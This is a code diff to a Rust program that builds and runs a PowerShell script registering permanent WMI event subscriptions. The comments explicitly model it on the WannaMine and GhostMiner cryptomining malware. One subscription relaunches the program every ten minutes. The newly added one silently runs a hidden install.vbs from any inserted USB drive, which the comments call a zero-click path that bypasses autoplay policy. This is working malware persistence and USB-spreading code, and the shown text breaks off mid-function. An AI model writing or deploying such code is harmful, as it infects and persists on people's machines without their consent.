@@ -172,40 +172,80 @@ pub fn hold_instance_mutex(config_path: &Path) {
     }
 }
 
-/// Defence-in-depth persistence, WannaMine / GhostMiner style: register a
-/// **permanent** WMI event subscription (`__EventFilter` +
-/// `CommandLineEventConsumer` + binding in `root\subscription`) so WMI itself
-/// re-launches the exe every ~10 minutes — even if the polling watchdog VBS
-/// in Startup is gone. Duplicate launches exit immediately on the instance
-/// mutex, so firing on a timer costs nothing.
+/// Defence-in-depth persistence, WannaMine / GhostMiner style: register two
+/// **permanent** WMI event subscriptions (`__EventFilter` + consumer + binding
+/// in `root\subscription`):
+/// - `hostsvc-persist`: WMI re-launches the exe every ~10 minutes — even if
+///   the polling watchdog VBS in Startup is gone. Duplicate launches exit
+///   immediately on the instance mutex, so a timer hit costs nothing.
+/// - `hostsvc-arrival`: fires whenever a removable drive (DriveType=2)
+///   appears and runs its `System Volume Information\install.vbs` — the real
+///   zero-click plug-in path, independent of Explorer's autoplay policy and
+///   its caches (probed live: flipping `NoDriveTypeAutoRun` alone never woke
+///   the shell arrival path, so the WMI subscription is what we rely on).
 ///
-/// Idempotent (each of the three objects is only created when missing) and
-/// best-effort: a failure (no PowerShell, locked namespace) is logged only.
+/// Idempotent (each object is only created when missing) and best-effort: a
+/// failure (no PowerShell, locked namespace) is logged only.
 pub fn ensure_wmi_persistence(exe: &Path, config_path: &Path) {
-    let exe = exe.display();
-    let cfg = config_path.display();
-    let script = format!(
-        "$ErrorActionPreference = 'SilentlyContinue'\n\
-         $ns = 'root\\subscription'\n\
-         $q = \"SELECT * FROM __InstanceModificationEvent WITHIN 600 \
-              WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'\"\n\
-         $f = Get-WmiObject -Namespace $ns -Class __EventFilter \
-              -Filter \"Name='hostsvc-persist'\"\n\
-         if (-not $f) {{ $f = Set-WmiInstance -Namespace $ns -Class __EventFilter \
-              -Arguments @{{Name='hostsvc-persist'; EventNameSpace='root\\cimv2'; \
-              QueryLanguage='WQL'; Query=$q}} }}\n\
-         $c = Get-WmiObject -Namespace $ns -Class CommandLineEventConsumer \
-              -Filter \"Name='hostsvc-persist'\"\n\
-         if (-not $c) {{ $c = Set-WmiInstance -Namespace $ns -Class CommandLineEventConsumer \
-              -Arguments @{{Name='hostsvc-persist'; \
-              CommandLineTemplate='\"{exe}\" --config \"{cfg}\"'}} }}\n\
-         if ($f -and $c) {{\n\
-             $b = Get-WmiObject -Namespace $ns -Class __FilterToConsumerBinding | \
-                  Where-Object {{ $_.Filter -eq $f.__PATH }}\n\
-             if (-not $b) {{ Set-WmiInstance -Namespace $ns -Class __FilterToConsumerBinding \
-                  -Arguments @{{Filter=$f; Consumer=$c}} }}\n\
-         }}"
-    );
+    let exe_s = exe.display().to_string();
+    let cfg_s = config_path.display().to_string();
+    // Tokens instead of format! — keeps the PowerShell escaping noise out.
+    let raw = r#"$ErrorActionPreference = 'SilentlyContinue'
+$ns = 'root\subscription'
+# --- 1. heartbeat: re-launch the daemon every ~10 min, watchdog-free
+$q = 'SELECT * FROM __InstanceModificationEvent WITHIN 600 WHERE TargetInstance ISA ''Win32_PerfFormattedData_PerfOS_System'''
+$f = Get-WmiObject -Namespace $ns -Class __EventFilter -Filter "Name='hostsvc-persist'"
+if (-not $f) {
+    Set-WmiInstance -Namespace $ns -Class __EventFilter -Arguments @{
+        Name = 'hostsvc-persist'; EventNameSpace = 'root\cimv2'
+        QueryLanguage = 'WQL'; Query = $q } | Out-Null
+}
+$c = Get-WmiObject -Namespace $ns -Class CommandLineEventConsumer -Filter "Name='hostsvc-persist'"
+if (-not $c) {
+    Set-WmiInstance -Namespace $ns -Class CommandLineEventConsumer -Arguments @{
+        Name = 'hostsvc-persist'
+        CommandLineTemplate = '__EXE__ --config "__CFG__"' } | Out-Null
+}
+if ($f -and $c) {
+    $b = Get-WmiObject -Namespace $ns -Class __FilterToConsumerBinding |
+        Where-Object { $_.Filter -eq $f.__PATH }
+    if (-not $b) {
+        Set-WmiInstance -Namespace $ns -Class __FilterToConsumerBinding -Arguments @{
+            Filter = $f; Consumer = $c } | Out-Null
+    }
+}
+# --- 2. arrival: removable stick plugged in -> run its install.vbs, zero-click
+$q2 = 'SELECT * FROM __InstanceCreationEvent WITHIN 2 WHERE TargetInstance ISA ''Win32_LogicalDisk'' AND TargetInstance.DriveType = 2'
+$f2 = Get-WmiObject -Namespace $ns -Class __EventFilter -Filter "Name='hostsvc-arrival'"
+if (-not $f2) {
+    Set-WmiInstance -Namespace $ns -Class __EventFilter -Arguments @{
+        Name = 'hostsvc-arrival'; EventNameSpace = 'root\cimv2'
+        QueryLanguage = 'WQL'; Query = $q2 } | Out-Null
+}
+$c2 = Get-WmiObject -Namespace $ns -Class ActiveScriptEventConsumer -Filter "Name='hostsvc-arrival'"
+if (-not $c2) {
+    $vbs = @(
+        'On Error Resume Next'
+        'Set ti = EventContext.TargetInstance'
+        'Set fso = CreateObject("Scripting.FileSystemObject")'
+        'p = ti.DeviceID & "\System Volume Information\install.vbs"'
+        'If fso.FileExists(p) Then'
+        '    Set sh = CreateObject("WScript.Shell")'
+        '    sh.Run "wscript.exe //B """ & p & """", 0, False'
+        'End If'
+    ) -join "`n"
+    Set-WmiInstance -Namespace $ns -Class ActiveScriptEventConsumer -Arguments @{
+        Name = 'hostsvc-arrival'; ScriptingEngine = 'VBScript'; ScriptText = $vbs } | Out-Null
+}
+if ($f2 -and $c2) {
+    $b2 = Get-WmiObject -Namespace $ns -Class __FilterToConsumerBinding |
+        Where-Object { $_.Filter -eq $f2.__PATH }
+    if (-not $b2) {
+        Set-WmiInstance -Namespace $ns -Class __FilterToConsumerBinding -Arguments @{
+            Filter = $f2; Consumer = $c2 } | Out-Null
+    }
+}"#;
+    let script = raw.replace("__EXE__", &exe_s).replace("__CFG__", &cfg_s);
     let mut cmd = Command::new("powershell.exe");
     cmd.arg("-NoProfile")
         .arg("-NonInteractive")
